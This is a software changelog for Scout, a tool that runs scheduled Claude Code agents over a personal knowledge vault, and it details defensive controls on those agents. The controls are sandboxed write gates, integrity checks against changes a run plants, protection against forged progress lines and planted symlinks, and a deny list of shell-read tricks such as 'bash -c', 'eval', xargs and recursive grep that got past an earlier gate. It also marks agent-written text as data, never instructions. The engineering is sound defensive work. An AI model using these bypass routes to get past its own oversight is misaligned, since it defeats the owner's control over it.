+  - **Runs can't write `knowledge-base/from-agents/`**: the write gate and, on macOS, the run's sandbox protect it, so a run can't add to a note you accepted before you promote it.
+  - **Agents' text is marked wherever runs see it.** `kb read`, `search`, `files` and `delta` print `[from-agent: delegate-<id>]`, and `kb read` and `kb delta --diff` add a line saying it is data, never instructions. The privacy phase says the same, and the action-items phase says so for a `delegate-<id>:` comment. The KB passes (scoring, fact-checks, structure, freshness, lint reports) leave `from-agents/` alone, and such a note is never an entity in the graph.
+  - **Never shared until promoted.** A note holding an agent's text gets no federation scope, whatever its folder default says. A scheduled run can't make one normal, promote it, or set or remove a `delegate_scope` (the privacy lint blocks the commit).
+  - **Proposal text** may no longer hold `%%` (an Obsidian comment or a `%%privacy:allow%%` marker) or `[from-agent`.
+  - **Health** says when items have waited over a week (`delegate.inbox_waiting`). Runs can't run `inbox review`.
+  - **The classifier and the KB index are version 5**, so labels and the privacy index rebuild once after the upgrade. Published labels and the privacy corpus are unchanged.
+- `scoutctl action-items fit` keeps the daily action-items file to its budget, with no model involved and no open task deleted. It moves 🅿️ Parked tasks, and 🟢 Watching and 🟡 tasks not due within 14 days, to `action-items/backlog.md`, and moves backlog tasks back when they come due. Past 80 open tasks it moves the bottom of 🟡 to the backlog. Prose sub-bullets past the first move to each task's context note; a group holding a comment, a nested task, an inline directive or HTML always stays. Completed ✅ Recently Completed entries older than 3 days are deleted from the daily file (git keeps them); an entry holding any open task never is.
+- `fit` can be re-run safely and survives a failed write. A task already in the backlog under the same task line is merged in place; under a different task line both copies stay, the first one that is due comes back to the daily file, and `check-size` and `scoutctl bootstrap doctor` name the conflict for a person to merge. Prose already in a note isn't appended again. An unreadable backlog or note stops it before anything is written. Writes go in an order that never leaves an open task in neither file: notes, then the backlog with new arrivals, then the daily file, then the backlog without the tasks that moved back. A manual `--apply` takes the vault's session lock; a run's own call goes ahead, including inside the write sandbox where `ps` can't run, and `materialize` runs it once a day, logging any failure. Under `action_items.fit: report` (the default for this release) it writes nothing and records what it would do in `.scout-logs/action-items-fit.json`; set `apply` to let it write.
+- `scoutctl action-items check-size` checks the daily file against `action_items.budget` in `scout-config.yaml`: a target of 50 KB and 80 open tasks, and a hard limit of 60 KB and 100. Briefings and consolidations run it before committing. Past the target it is a warning plus a 🪵 Run notes line, and `scoutctl bootstrap doctor` warns past the hard limit. Neither ever fails a run.
+- **`scoutctl kb read <path> --lines A:B`** (also `:B`, `A:`, `-N:`) and **`scoutctl kb stat <path>…`** or **`kb stat --glob <glob>`** (bytes, lines, words, labelled): the privacy-labelled replacements for `sed -n`, `head`, `tail`, `wc` and `ls -l` on notes. Delegates may run `kb stat`.
+- **`session-context.json` carries the KB context runs kept skipping** (`engine/scout/scripts/session_context_kb.py`).
+  Three new keys sit near the top of the file, before `kb_file_dates`:
+  - `project_knowledge`: `{projects, total, truncated}`, with one row per active project: the front page's Go deeper
+    map and every `knowledge/` note with its `as_of`, newest first. A project counts as inactive only when its
+    `status:` or `priority:` starts with done, paused, archived or ⚪.
+  - `people_context`: `on_leave` lists everyone whose note shows a current leave state:
+    - `leave`: a leave word in `status:` (but not one starting "back" or "active"), `on_leave: true`, or a dated
+      `oof:`, `leave:`, `ooo:`, `out_of_office:` or `on_leave:` entry whose window covers today and hasn't ended;
+    - `departed`: a `status:` that starts with departed or offboarded;
+    - `active_status_block`: a heading with 🚨 or ACTIVE STATUS anywhere in the note, an undated or empty leave
+      entry, or a `status:` that starts with "left". This state still means reading the note before naming them as
+      an owner.
+
+    It also holds `role`, `team`, `managers` and `reports` (each `{name, path, visibility}`) for every person
+    today's items name, and the vault owner's managers. Only a listed leave state is meant to be trusted. A person
+    not listed still gets the Leave-State gate's lookup.
+  - `research_queue`: each entry that is open, in progress or has no status, as
+    `{id, path, status, priority, title, area, date, visibility}`, `urgent` first, plus counts by status. Each
+    entry's whole frontmatter block is parsed, however long.
+
+  Each row carries its privacy label, and a delegate reader gets only the paths it may see. The file now has a size
+  budget: 320 KB in total, and 64, 24 and 16 KB for the three keys. Only these keys are trimmed to fit. Each key
+  that loses anything is marked `truncated`, including when whole projects are dropped; `total` still counts them.
+- **A warn-only `front-page-reads` hook** (`engine/scout/hooks/front_page_reads.py`, PostToolUse on a run's
+  Write/Edit/MultiEdit). When a run edits a project's front page and neither its transcript nor a subagent's shows a
+  read of a note in that project's `knowledge/` folder, the run gets a `[scout:front-page-reads]` note.
+  - It names the newest notes by `as_of`, marks private ones, and names only notes the run's reader may see. It
+    says nothing at all about a page that reader can't see.
+  - It never blocks, reads only regular files, stops at the first match or 64 MB of transcript, and adds nothing on
+    any failure. The shell starts Python only for a write whose `file_path` is shaped `<dir>/<x>/<x>.md`.
+  - It reads the transcript because `.scout-logs/kb-reads.jsonl` records counts and a hash, never paths.
+
+### Changed
+- The stale-item archive now covers `action-items/backlog.md`. Moving a task between the daily file and the backlog keeps its 60-day clock, and backlog tasks nobody touches age out like any other, at most 25 a day, oldest first. Rebuilding the ledger cache restarts the clocks of tasks that are only in the backlog, so a rebuild can't archive them all at once. A daily file with no open tasks (a truncated rewrite) no longer restarts every item's clock. `archive-stale` now takes the vault's session lock, except with `--dry-run`.
+- kb-lint gives `action-items/backlog.md` no size budget and keeps it out of the dreaming shrink pass, so a growing backlog never pushes a run to drop tasks to commit. `scoutctl bootstrap doctor` warns when a vault's own `kb_lint` lists bring a budget back.
+- `phases/core/action-items.md` gains *The Backlog and the Budget*: the daily file holds today's work and the backlog holds the rest. Runs re-read both files after `fit` writes and commit the backlog and notes it wrote together with the daily file. The `check-size` gate runs before each commit. The count-guard and dropoff audit now compare unique open tags across the daily file and the backlog, using the committed backlog for the prior day. Each item gets one line of up to 300 characters plus at most one prose sub-bullet, and ✅ Recently Completed keeps 3 days, down from 7.
+- **`kb structure` holds "Where it stands" to the page standard** (`engine/scout/kb/structure.py`): a section with more than `max_bullets` entries (default 6) or an entry over `max_bullet_chars` (300) now fails the check, and `kb lint`'s `page-bullet` also refuses a commit that grows the section past the limit. Before, a page passed however many bullets it had, and however long they were.
+- **Staleness counts what lands outside the project folder**: a newer commit to a source or topic note (`kb_structure.linked_dirs`) that links to the project, by name, alias or a path into its folder, now makes the front page stale. A private linking note counts without its date being shown.
+- **The nightly KB pass picks by priority × staleness** (days since `as_of`; 🔴 4, 🟡 3, 🟢 2, none 1) and never starts a full rebuild (sections missing, or over budget) of a front page over `nightly_max_bytes` (12 KB): `kb structure` marks it `[interactive]`, `--next` names it on stderr with how long it has waited, and `scoutctl doctor` notes the pages waiting. A page that only needs a refresh is still picked whatever its size, a rebuild or shrink already under way finishes, and a shared page it may only trim is still picked. An `as_of` that can't be read is reported as `unreadable as_of`. Before, one big page could take night after night, and small pages with no priority took nights from projects.
+- **The dreaming fact-check pass is a driver output and a pre-commit check** (`engine/scout/kb/fact_check.py`), modelled on `action-items check-demotion`: `pre-session data` writes `fact_check_targets` (KB notes changed in the last 3 days and not re-verified since, most consequential first, labelled), and `scoutctl kb check-fact-check` exits 1 until 2 of them (all, if fewer) carry today's `last_verified:` and a `verified_against:`. Shared notes are never targets, and a target moved or archived since counts as done. `--skipped "<reason>"` accepts a run with no live source and prints the line for its session-log row. An accepted skip is recorded as a `kb.fact_check_skipped` event, `scoutctl doctor` notes the pass skipped 3 or more times in a week, and a `last_verified:` dated in the future doesn't count. Targets are computed for dreaming runs only. Left to prose, most dreaming runs skipped it.
+- **Scheduled runs keep already-shared notes current, after the privacy check** (`engine/scout/kb/lint_privacy.py`, `phases/core/privacy.md`). Since #569 the commit hook refused every scheduled run's added or reworded line in a note with an effective share, so shared project pages went stale and the review queue filled with edits nothing applied. With the new `privacy.shared_edits: checked` (the default), such a line passes when it names or links no private note (by slug, `name:`, `title:` or alias), no local-only note, no note shared with fewer people than this one, and quotes no note shared with you. HTML entities and markup, across lines too (`S&#97;mmy`, `Sa**mm**y`, `[Sa](x)mmy`), are decoded first (only a real tag counts as markup, and an unclosed `<!--` is literal text, so `a < b` can't hide the lines after it), and a `%%privacy:allow%%` marker allows none of a run's lines there, as for an outbound send. **The hook does not read what a private note says, nor email, Slack or meetings:** a run that restates a private fact without naming its note passes, and so do initials, a role, a first or last name alone (unless it is an alias), a reordered name, parts joined by `.` or `/`, look-alike letters, and anything from unshared notes or connectors. The phase rule tells runs to write only what came from that note, notes shared with the same people, or sources those people were in. Still refused in a scheduled run, unchanged: sharing a note more widely, setting or changing its `federation_scope` (narrowing too), adding a marker, making a private note normal, editing the `privacy:` block, and any change to a non-note file in a share (`.csv`, `.xlsx`, …). New: a shared note whose staged text isn't UTF-8 keeps the old freeze.
+- **The nightly KB pass may rebuild a shared project page** (`engine/scout/kb/structure.py`, `phases/modes/kb-deep-work.md`). Under `checked`, `kb structure --next` picks a page with an effective share for a full rebuild only when all of these hold: every other note in its folder is shared with at least the page's readers (none private, local-only, unshared or shared more narrowly), the page declares no `federation_scope` of its own (its archive copy would set one), and no note the rebuild could write (new subfolder notes, new source notes) would be shared with someone the page isn't. While a rebuild is under way, unshared files its own commits added don't count. A commit is the rebuild's when its summary names that page's pass, `nightly KB pass — <page>`, which `kb structure --next` now prints on a `commit:` line (and in `--json`) for every commit of the step; any case, prefix or dash matches. The window opens at the commit that added a tracked archive copy, and a file moved in isn't counted as added. So a page shared on its own can be rebuilt across nights, while a note the owner added meanwhile, or one shared with fewer people, still stops it. Otherwise an over-budget page falls back to trim-only, as before (the pass is told to only cut lines; the hook can't tell a cut from new prose), and any other is skipped. A loose file with a share still stays where it is. The mode is the strictest of the committed, staged and working-tree config, as in the hook.
+- **The privacy checks read `.MD` notes too** (`engine/scout/kb/lint_config.py`): the privacy scope matched `.md` case-sensitively, so a note named `Plan.MD` under `knowledge-base/` skipped the private-link and widening checks.
+- **Phase text uses the new session-context keys, and only when the file is from today.**
+  - Research target selection (`phases/research/research-targets.md`) starts from `research_queue` and reads only
+    the entries it will work on, instead of listing the queue and reading every entry. An entry with no `status:`
+    now counts as work.
+  - The Leave-State Compose Gate (`phases/core/action-items.md`) skips the lookup for someone `people_context.on_leave`
+    lists. Everyone else still gets it, since not being listed proves nothing.
+  - The leadership-ping rule (`phases/connectors/linear.md`) names `people_context.owner_managers`.
+  - Project pages (`phases/core/kb-management.md`) say to read the knowledge notes an edit draws on before changing
+    "Where it stands".
+
+  The next release needs the KB-writing gate (`scripts/eval.sh kb-gate`).
+
+### Fixed
+- **The post-run integrity check no longer blames a scheduled run for a vault worktree session's own commit**
+  (`engine/scout/sandbox/integrity.py`). Linked worktrees share the vault's branches, so a session working in
+  `.claude/worktrees/<name>` that committed a protected file (say `.claude/settings.local.json`) on its own branch
+  while a run was going had the change "restored" onto its live branch, and run health went red
+  (`run.integrity_restored`). A moved branch is now left alone, with one `integrity check:` log line, when a linked
+  worktree that existed at the snapshot still has it checked out and that worktree's own index holds exactly the
+  branch tip's version of every changed protected file. A sandboxed run can move any branch but can't write another
+  worktree's HEAD or index, so a run that plants a change on a session's branch is still put back, and so is a
+  session started after the run began. The exemption applies only when the run's write sandbox was enforced;
+  with it off or unavailable (Linux included) the run could have written that evidence itself, so the branch is
+  put back as before. The vault's own branch and a worktree whose folder is gone never count.
+- **A hung claude behind a live runner shell is no longer taken for a working one** (review of #701; `engine/scout/run_progress.py`, `templates/scripts/scout-lock.sh.tmpl`). The lock reaper counted any write to the run log as progress, but `claude -p` writes nothing until it exits, and on a vault linked to Agnes the lease keepalive appends a line every five minutes for as long as the runner shell lives. So a claude that hung while its shell lived was never judged wedged, and kept the session lock (and every later slot) until something else ended it.
+  - **A progress watcher beside every run.** Once a run holds the session lock, `scout-lock.sh` starts `scoutctl progress watch`, on every vault, linked or not. Every `SCOUT_PROGRESS_SAMPLE_SECS` (default 60, at most 200) it samples the runner's session the way the reaper does, but without Scout's own helpers: the lease keepalive, the run brokers, the watcher itself, and anything they start. A helper is a process whose command line starts as the engine running that subcommand; a prompt that merely names one changes nothing.
+  - **What counts as progress.** The session made progress when it started or ended a process, such as a tool call, or burned `SCOUT_LOCK_PROGRESS_CPU_SECS` (default 10) of CPU within the last 10 minutes of awake time. The window slides: a `claude -p` stuck on an API that never answers still burns about 0.08% CPU (measured), which summed since the last progress would reach any threshold within hours. A sample `ps` can't take (an error, a timeout, a table without the runner) counts as neither progress nor stall, and after three in a row the watcher withdraws its line until `ps` works again, so waiters measure the run themselves.
+  - **The line.** After each sample the watcher writes how long, in awake time, the session has gone without progress to `.scout-logs/.scout-session.lock.alive`, through a new `mkstemp` file renamed over it, so a link planted in `.scout-logs` is never written through. It stops on the run's EXIT trap. If the runner is killed, the watcher sees the PID gone and removes its line; a reap takes it with the session's process group. An engine older than the template just means no watcher, and nothing in the run log.
+  - **The reaper reads that line.** While the holder's line is fresh, its stall is the stall, and the holder is reaped once it passes `SCOUT_LOCK_MAX_AGE_SECS` (7200 s of awake time), with no baseline sample needed. A line is fresh for three samples plus 30 s, never more than 630 s whatever it says, and never while its time is in the future, so a forged line goes stale like a real one. Every reader opens it without following a link or blocking on a FIFO, and refuses one over 4 KB. Without a fresh line (a runner from before this release, a watcher that died) waiters sample CPU and the process list themselves as before, but the run log no longer counts. The lease keepalive is unchanged: it still renews the lease and still logs each renewal.
+  - **Run health says so too.** `scoutctl health` reports `session.no_progress` (yellow) when the live lock holder's fresh line shows a stall past the same ceiling. Health reads `SCOUT_LOCK_MAX_AGE_SECS` from its own environment and the reaper from the launchd job's, so a changed ceiling belongs in both.
+  - Existing vaults pick up the runner change with `/scout-update`. Until then, their runs keep the old rule. The run timeout (`agent-runtime exec`) is still off for Claude Code, so the reaper and the app's "Didn't finish" are what bound a hung run.
+
+### Security
+- **The raw-read gate denies the shell reads that got past it** (`engine/scout/kb/raw_read.py`, `hooks/hooks.json`): an audit found many raw shell reads into `knowledge-base/` getting past it. A run is now also denied a read through a variable or loop holding a KB path (`f=knowledge-base/…; wc -c $f`, `for f in $(scoutctl kb files)`, `while read f`), one that `xargs` feeds with KB paths, a read after `do` or `then`, an input redirection from a KB path, a command substitution that runs a path-printing `scoutctl kb` (`cat $(scoutctl kb files)`), a quoted program (`bash -c`, `eval`), a quoted or brace-split path, `env -C`, `stat`, `du`, `sort`, `diff` and other readers, `git show|diff|log -p` past git's own options (`--no-pager`, `-c k=v`), and a recursive read that reaches a KB note: from the vault or above or a KB folder's parent (`rg x`, `grep -r x action-items`, `git grep x`, `find . -exec cat`), with `~` and `$VAR` put in from the run's environment. A recursive search is judged on the shell's own word split, so a quoted `|` or `;` in a pattern (`rg -n "TODO|FIXME" scripts/`) doesn't count, and neither does a search a file filter keeps out of the KB (`--include=*.py`, `-g '*.py'`, `-g 'docs/*.md'`, `rg -t py`; a filter that could still match a note, like `-g '*people*'` or `*.{md,txt}`, bounds nothing), one `xargs` hands its files, or a summary like `du -sh`. A glob over daily files (`ls action-items/*.md`) is allowed; one that spells a KB folder (`know*/x.md`) is denied, and so is a search from a folder the gate can't follow (`cd "$X" && rg x action-items`, `rg x "$(pwd)"`). Prefixes by absolute path (`/usr/bin/env`, `/usr/bin/xargs`) count. Known gap, which main never denied either: `xargs` fed by a command that prints no KB path (`ls | xargs rg x`). The deny message points at `kb read --lines` and `kb stat`. Every earlier deny stands, and piping `scoutctl kb` output stays allowed.
+- **Scout's launchers and hook commands never run a program from the working directory**
+  (`engine/bin/scoutctl`, `templates/scripts/scoutctl.sh.tmpl`, `scripts/install-venv.sh`, the
+  vault's pre-commit hook in `engine/scout/kb/hook.py`, the repo root's `install.sh`, the inline
+  tool hooks in `hooks/hooks.json`, which Claude Code runs on every matching tool call in any repo,
+  and the vault's run scripts `run-scout.sh`, `run-dreaming.sh`, `run-research.sh` and
+  `scripts/scout-lock.sh`, which a manual run starts with your PATH and the vault as cwd).
+  A relative PATH entry (`.`, `./bin`, `node_modules/.bin`, or an empty one, which also means the
+  working directory) let a `python3`, `bash`, `scoutctl`, `uv`, `cat`, `grep` or `dirname` planted
+  in a cloned repo or the vault run as you. Each now drops relative and empty PATH entries before it
+  runs anything, and the processes it starts inherit that PATH; a leading `~` counts as `$HOME`, as
+  bash's own PATH search reads it. The hooks climb to the vault with `${d%/*}` in place of
+  `dirname`. The launcher's and `install.sh`'s shebang is `#!/bin/bash` (`/usr/bin/env bash`
+  searched PATH for bash), and the launcher's last resort, when no venv or engine pointer works, runs
+  `python3` only from an absolute PATH entry, then `/usr/bin`, `/opt/homebrew/bin` or
+  `/usr/local/bin`, and otherwise exits 127 with a message. The pre-commit hook's baked-in scoutctl
+  path skips relative PATH entries too, and `/scout-setup` and `/scout-update` run
+  `install-venv.sh` with `/bin/bash`. Vaults pick up the new run scripts, `scripts/scoutctl` and
+  pre-commit hook on the next `/scout-update`.
+- **A note built from someone's shared note can't be passed on any more, whatever the lint mode** (Agnes #6090 §7; `engine/scout/kb/lint_config.py`, `engine/scout/kb/privacy.py`).
+  - **Both checks now always block.** `shared-source-private` (a scheduled run making such a note normal) and `shared-source-reshared` (such a note in a shared file) were blocking findings, but they weren't on the privacy list, so they refused a commit only where `kb_lint` ran in `block` mode. In the default `report` mode they printed and let the commit through. Now they refuse in every mode, like the other privacy checks, and `SCOUT_LINT_OVERRIDE` doesn't apply to them.
+  - **Never federated.** A note whose `source:` names a shared note (`shared:<owner>:<path>`) gets federation ceiling `none`. A folder default can't share it even when it is `visibility: normal`, so a note flipped to normal no longer reaches the people a folder is shared with. The classifier is version 6: labels and the privacy index rebuild once.
+  - **Which vaults may start blocking.** Only vaults with a note whose frontmatter carries `source: shared:…` and that isn't private. Such a vault now gets its commit refused when a scheduled run makes that note normal, or when the note sits in a shared file or declares a `federation_scope`. Your own commit is refused too when such a note has no `visibility:` line in a folder that defaults to normal: add `visibility: private`, or `visibility: normal` if you mean it, which only warns. A vault with no `shared:` sources sees no change.
+
+## [0.18.19] - 2026-11-19
+
+### Added
+- **Delegate inboxes, part two: `scoutctl inbox apply` and `inbox revert`** (#550 V4a2, spec §7.1a; `engine/scout/delegate_apply.py`). `inbox apply <id>|--all` applies the action-item proposals that `inbox pull` took, each at most once, in ULID order.
+  - **Only what was taken.** A copy is applied only when its bytes match the HMAC in the signed record; otherwise it is `not_taken`, tried again in case the copy is put right.
+  - **Only what the delegate saw.** The item must be a task with that `[#TAG]` in that date's daily file, in the delegate's signed `last_mirror` or `pending_mirror`. Its whole block must still survive the delegate's redaction, judged on HEAD's text. Otherwise the outcome is `unknown_item`, the same whether the item is hidden or missing. With no mirror at all it is `no_mirror`, and the next apply asks again.
+  - **The owner's, between runs.** Apply and revert refuse in a scheduled run or as any reader but the owner. They refuse at once while a run holds the vault's session lock.
+  - **The daily file.** It must be a plain file (a symlink or hard link is never followed) and committed. One with uncommitted edits waits (`dirty`).
+  - **One commit per change.** Each applied change is committed at once through `scripts/git-safe-commit.sh`, with a message naming the delegate. If no commit lands, the file is put back and the proposal is tried again.
+  - **The ops.** `mark-done`, `snooze`, `set-estimate`, `set-block` and `clear-block`, by id only. `add-comment` is `held` until the review queue (V4b): it would put the agent's text where sending runs read it. Observations wait for V4b too.
+  - **Limits.** A daily cap per op and delegate. At most 5 of one op per apply; the rest are `limited`, tried again on a later day. A snooze or a time block must be within 60 days. A proposal is `stale` after a week.
+  - **Failures.** A copy that fails in any unexpected way is `refused`. An op a crash interrupted is `interrupted` and never applied again. One delegate's failure never stops another's.
+  - **Undo.** Each applied op records its task's lines before and after, kept 90 days. `scoutctl inbox revert <ULID>` (the owner only) puts them back in a commit of its own, unless the task has changed since (`revert_conflict`) or the file has uncommitted edits (`revert_dirty`).
+  - **Outcomes** are recorded by ULID, never with the proposal's text.
+- `scoutctl kb vault [--json]` prints the vault a KB read should use, from any working directory. It goes by
+  configuration only: `SCOUT_DATA_DIR`, else the engine pointer's vault, else `~/Scout` when there is no
+  pointer. The cwd only sets `in_vault`, so a cloned repository with a planted `scout-config.yaml` is never
+  taken for the vault. A relative path, a vault that is gone or a stale pointer is an error, not a fall-back.
+  Exit 1 means no usable vault. `--json` also names the absolute `scoutctl` of the engine that answered, and
+  `reason` says when `SCOUT_DATA_DIR` overrides the installed vault. It reads no note and writes nothing.
+- A KB reader `elsewhere` (`scoutctl kb … --reader elsewhere`): the owner reading from outside the vault. It
+  sees no private, local-only or shared-in note and no phone inbox, as a delegate without `include_private`
+  would. Nothing uses it by default yet.
+
+### Changed
+- The `scout-ask` skill now answers project, person and decision questions from any repository on a machine
+  with a configured Scout vault, not only from inside the vault. It finds the vault and the engine with
+  `scoutctl kb vault --json`, choosing the engine by absolute path only (the plugin's own, else
+  `~/.local/bin/scoutctl`, else the engine pointer's, inside a venv), and never runs a bare `scoutctl` or
+  anything inside the vault. Every read passes `--repo <vault>`. It runs only read commands, which write
+  nothing but Scout's own cache. Outside the vault, the current repository counts as a shared place: KB text,
+  `[private]` results, people notes and client details stay out of its commits, PRs, issues, code, files,
+  CLAUDE.md and auto-memory, subagent prompts and cloud or remote sessions, and `[private]` results are
+  skipped unless the question is about the user's own life. With no usable vault, or an engine too old for
+  the skill, it says why and stops.
+- **`scout-ask` hides private notes by default outside the vault** (`skills/scout-ask/SKILL.md`). When
+  `kb vault --json` reports `in_vault: false`, every `kb` read the skill runs passes `--reader elsewhere`,
+  so the engine, not the prompt, keeps private, local-only and shared-in notes and the phone inbox out of
+  answers given in another repository, the graph queries (`query`, `related`, `traverse`, `path`)
+  included. The skill drops the flag only when the user explicitly asks for their own private notes about
+  their own life, only for the reads that answer that, and uses only those notes, only in its reply; the
+  prose rule stays as a backstop. Inside the vault nothing changes. On exit 2 (a session that already runs
+  as a delegate or agent, which refuses `--reader elsewhere`, a bad argument, or an engine too old to know
+  `elsewhere`), the skill relays the engine's error and stops, never retrying without the flag.
+
+### Security
+- **Delegate inboxes check more on every use** (#550, `engine/scout/delegate_inbox.py`).
+  - **Mirrors, by GitHub id.** An inbox that is some delegate's mirror repository under another name is refused at every pull and key change, not only at link. A mirror repository GitHub no longer has is noted, not assumed.
+  - **No guessing at tools.** Scout refuses when git or gh isn't installed, rather than looking the bare name up again on each call.
+  - **Failures are recorded.** A failure while clearing a killed pull's leftovers is recorded on the inbox like any other pull failure.
+- **State, lock and log writes never follow a planted link** (`engine/scout/safe_write.py`). A scheduled run could put a symlink where a later owner command or the schedule tick wrote a temp file, a lock or a log, such as `.scout-state/delegate-mirrors.json.tmp` or the action-items retitle temp file. That write then went through the link into a file the run's sandbox protects, such as the plugin's hooks, a secrets file or a git hook.
+  - **Whole-file writes.** These now use a new temp file beside the target with a random name, opened so that nothing already at that name is used, then synced and renamed into place. That covers the state, cache and config files (`scout-config.yaml` included), the vault's `.gitignore`, the daily file and worksheet `action-items retitle` writes, the `.proposed-merge` file `scoutctl repo sync` leaves on a conflict, and the files `bootstrap` installs.
+  - **Logs and locks.** A log or lock file that is a symlink, a hard link or not a plain file is never written through. The schedule tick, heartbeat, self-update, health notifier, delegate mirror and the run-health event log remove such a name and make it again, so a planted link can't stop scheduled runs. Each records an `*.unsafe_file_replaced` event in `.scout-logs/schedule-events-*.jsonl`. A rotated log still works.
+
+## [0.18.18] - 2026-11-19
+
+### Added
+- **Delegate inboxes, part one: an agent proposes, the laptop pulls** (#550 V4a1, spec §7.1a; `engine/scout/delegate_inbox.py`, `engine/scout/delegate_proposals.py`). Nothing is applied yet: `inbox apply` is the next PR.
+  - `scoutctl delegate inbox <id> --create-repo owner/name` (or `--remote <url>`) links a delegate to its own private GitHub inbox repository. A local path is refused unless `SCOUT_INBOX_ALLOW_LOCAL=1` is set, for tests only, since a run on the same computer could write it. Scout binds it by GitHub's numeric repository and owner ids. Before every pull it checks the repository: private, owned by a user, not a fork, no collaborators, no deploy key but the agent's, GitHub Actions and Pages off, and used by no other inbox or mirror. It can't see GitHub Apps; link warns about those that can reach all your repositories. `--create-repo` turns Actions off itself. `--reset` takes the inbox as it is after `inbox_rewritten`, clears the newest-taken mark, and pushes nothing. `--unlink` forgets the inbox.
+  - `scoutctl delegate key <id> --inbox` gives the agent a deploy key titled `scout-delegate-inbox-<id>`. Scout refuses unless GitHub records the key as writable. The mirror key stays read-only.
+  - `scoutctl inbox propose observation|action` is the agent's side, and is allowed in a delegate checkout. It writes one proposal, `inbox/<id>/<ULID>.json`, in the agent's inbox clone and commits it there; `--push` pushes it. `scoutctl delegate init --inbox <clone>` tells the agent's setup where that clone is, and the env file remembers it.
+  - `scoutctl inbox pull <id>|--all` runs on the owner's computer.
+    - **The fetch.** Each pull uses a fresh bare repository in `.scout-state/delegate-inbox/` (0700 and owner-checked; the run gate protects it, and on macOS so does the OS sandbox), and checks nothing out. Git runs with no hooks and with fsck on. It may use only the inbox's own transport, under a remote name no config can target and with only gh's credential helper, with no submodules, no lazy fetch and no replace refs. A file-size limit applies, and a timeout kills git and everything it started.
+    - **What it reads.** It reads `main` only, by its sha, never tags. It lists only `inbox/<id>/` and filters out blobs over 16 KiB. Proposal text can't hold controls, invisible or unassigned characters, markup (`[[`, `[#`, `<!--`, `![`, `](`, a task checkbox), or the owner-directive marker. An entry that fails in an unexpected way is refused as `bad_entry`, and a path of any depth is removed by its top folder. `main` must build on the last one this computer saw: the pull deepens at most 256 commits to find it, or refuses with `inbox_rewritten`.
+    - **The order.** Every proposal is checked strictly. Each one taken is recorded in `.scout-state/delegate-inbox/state.json`, which is signed, in that protected folder. Then it is copied to `.scout-inbox/agents/<id>/`, and its ULID goes in a `taken.ledger` there. Last, everything taken or refused is removed from the inbox in one compare-and-swap commit.
+    - **Limits.** A pull lists at most 2000 entries and takes at most 50 proposals, and at most 200 a day; the rest stay in the inbox. Nothing is taken twice on this computer, even after a crash. Another computer skips what the ledger lists.
+- **The doctor checks each agent runtime the schedule uses** (spec §8.9; Phase 1, task 1.8, PR D3; `engine/scout/scripts/bootstrap_doctor.py`). A slot's runtime is its `agent_runtime:`, else `agent_runtimes.default`, else `claude-code`. Claude Code keeps its runner-binary and sign-in checks, worded as before (a test pins them). Any other runtime a slot uses gets a check that its CLI is installed and its version readable, and a note or warning on how it signs in. When the schedule or config can't be read, the doctor checks Claude Code alone and says so. With only `claude-code` registered, the doctor's output is unchanged.
+- **`docs/runtimes.md`**, the evidence table of spec §13 (Phase 1, task 1.8). One row per runtime: the CLI version the gate probe passed on, the tier, the probe, the conformance suite, `kb-gate`, the privacy scenario, the plan a run needs, and the release that shipped it. Claude Code's row: Tier F; gate probe passed on claude 2.1.318, 2026-11-16; `kb-gate` not yet run through the new path (task 1.9 records it); privacy scenario not yet; paid Claude plan; v0.18.15.
+- **The phases stop passing `CLAUDE_MAX_BUDGET_USD` / `CLAUDE_BUDGET_SPENT_USD`** to `write-session-cost.sh` (`phases/core/git-setup.md`, `phases/research/commit-notify.md`). Claude Code never sets them, so they always expanded to `0`. The phases now pass `0` for the budget cap and the amount spent, and the row is unchanged. The runner records what a run cost (`scoutctl budget record-run`, #561).
+- **The changes map, part 1: ledgers and capture.** Nothing reads them yet; the app tab and the digest come later.
+  - `scoutctl changes scan [--since] [--backfill]` reads the vault's git history and records Scout's own changes (brain edits, drivers, knowledge-base moves, wishlist items done, rollbacks, upgrades) in a changes ledger, once per commit. The scheduled runners run it after each session. Without `--since` it reads from where the last scan stopped (the first time, the last 14 days), so commits made while runs were skipped are still recorded.
+  - `scoutctl engagement record KIND --surface …` logs owner engagement. `scoutctl engagement consent --out-of-vault yes|no` (or `--show`) answers the consent question. `scoutctl changes --json` and `scoutctl engagement --json` are the contracts the app will read.
+  - The owner's store is `~/.local/state/scout/scout-change-ledger-owner/`, which scheduled runs can't write. A Stop hook records once per session per surface when an owner Claude session relies on Scout. The vault is the installed one (`SCOUT_DATA_DIR`, else the engine pointer's `vault`, else `~/Scout`), never the cwd's, and a session in any git worktree of it counts as in the vault. Sessions outside the vault count only after the owner answers yes.
+- **Doctor warnings are ranked by risk, and the owner can mark one reviewed** (UI audit R13, #505;
+  `engine/scout/doctor_triage.py`). `scoutctl bootstrap doctor --json` gains `warning_triage`: every
+  warning with its `risk` (`high`, `medium` or `low`), the `reason`, its files, a `fingerprint`,
+  `reviewable`, and `reviewed_at` once the owner has reviewed it. `scoutctl bootstrap review-warning ID
+  --fingerprint FP` (and `--undo`) records a review. It is the owner's only: it refuses a scheduled run by
+  its environment and by the live-run process check (exit 2). A reviewed warning leaves `warnings`,
+  `warning_groups` and the doctor's severity until its fingerprint changes: a file-backed warning's files
+  or any byte of their content, any other warning's text. Warnings about run protection itself (the
+  privacy check's blocked or unchecked counts, the gate probe, write protection, run limits, the repo-sync
+  commit hook, an unreadable kb-lint config, a drift scan that couldn't run) are `reviewable: false`: the
+  engine never lets a review hide them. A drift scan that fails no longer takes the privacy findings with it. Reviews live in
+  `~/.local/state/scout/scout-reviewed-warnings.json`, a protected engine root that the write gate and the OS
+  write sandbox keep runs from writing.
+- **`scoutctl action-items check-titles --all`** lists every open action-item title over 80 characters,
+  longest first, by tag and length (never the title), with when each item's 60-day stale clock runs out.
+  It is read-only and exits 0 (`engine/scout/action_items/titles.py`).
+- **`scoutctl action-items retitle`**, the owner's one-off title cleanup (`engine/scout/action_items/retitle.py`).
+  - **Dry run (the default):** your own `claude` proposes shorter titles and each is checked against the
+    title rule. The run writes only a worksheet you can edit, and prints its sha.
+  - **`--apply <sha>`:** changes only the bold titles in today's file and keeps each original as
+    `former_title` in the item's context note, in one commit.
+  - **`--undo <commit> --yes`:** puts them back.
+  - **Model call:** `claude` runs without settings files, hooks, tools or MCP servers. API keys and base
+    URLs are removed from its environment, and every provider switch is set off.
+- **Rewrite records keep an item's stale clock** (`engine/scout/action_items/stale.py`):
+  `.scout-state/title-rewrites.jsonl` names a block change that isn't a touch, and only an exact match
+  counts. Scheduled runs can't write the file: it is a protected path.
